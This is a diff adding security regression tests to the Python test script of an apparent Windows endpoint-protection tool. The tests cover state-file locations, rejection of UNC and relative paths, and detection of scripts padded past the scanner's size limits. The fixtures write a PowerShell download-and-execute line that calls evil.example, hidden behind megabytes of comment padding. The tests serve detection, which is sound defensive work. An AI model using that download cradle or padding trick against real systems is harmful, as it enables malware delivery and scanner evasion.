@@ -319,6 +319,33 @@ if ok_w:
 check("kill_allowed rejects self pid", not winapi.kill_allowed(os.getpid())[0])
 check("kill_allowed rejects missing pid", not winapi.kill_allowed(999999)[0])
 
+# ---------------- R33-R35 安全回归 ----------------
+print("== R33-R35 ==")
+import selfdefense
+check("selfdefense pending in state dir", selfdefense.PENDING_FILE.lower().startswith(paths.SECURE_STATE_DIR.lower()), selfdefense.PENDING_FILE)
+check("selfdefense done/events/claims in state dir",
+      selfdefense.DONE_FILE.lower().startswith(paths.SECURE_STATE_DIR.lower())
+      and selfdefense.EVENTS_DIR.lower().startswith(paths.SECURE_STATE_DIR.lower())
+      and selfdefense.CLAIMS_DIR.lower().startswith(paths.SECURE_STATE_DIR.lower()))
+# R34 本地路径限制
+check("local_path_only rejects UNC", not winapi.local_path_only(r"\\127.0.0.1\c$\Windows\win.ini")[0])
+check("local_path_only rejects relative", not winapi.local_path_only(r"..\Windows\win.ini")[0])
+check("local_path_only allows local fixed path", winapi.local_path_only(os.path.join(ROOT, "x.txt"))[0])
+# R35 脚本 1MB 前缀填充绕过
+pad = os.path.join(ROOT, "padded_evil.ps1")
+with open(pad, "w", encoding="utf-8") as f:
+    f.write("#" * (1024 * 1024 + 50) + "\nInvoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.example/a.ps1')\n")
+rp = fileguard._static_analyze(pad, sig_result={"kind": "unsigned"})
+check("fileguard scans tail beyond 1MB padding", rp["level"] == "critical" and any(x["rule_id"] == "FG016" for x in rp["reasons"]),
+      (rp["level"], rp["score"], [x["rule_id"] for x in rp["reasons"]]))
+big = os.path.join(ROOT, "big_evil.ps1")
+with open(big, "w", encoding="utf-8") as f:
+    f.write("#" * (17 * 1024 * 1024) + "\nInvoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.example/a.ps1')\n")
+rb = fileguard._static_analyze(big, sig_result={"kind": "unsigned"})
+check("fileguard scans tail of >16MB padded script", any(x["rule_id"] == "FG016" for x in rb["reasons"]),
+      (rb["level"], [x["rule_id"] for x in rb["reasons"]]))
+os.remove(big)
+
 print("\nRESULT:", "ALL PASS" if not fails else ("FAILURES: " + ", ".join(fails)))
 shutil.rmtree(ROOT, ignore_errors=True)
 sys.exit(1 if fails else 0)
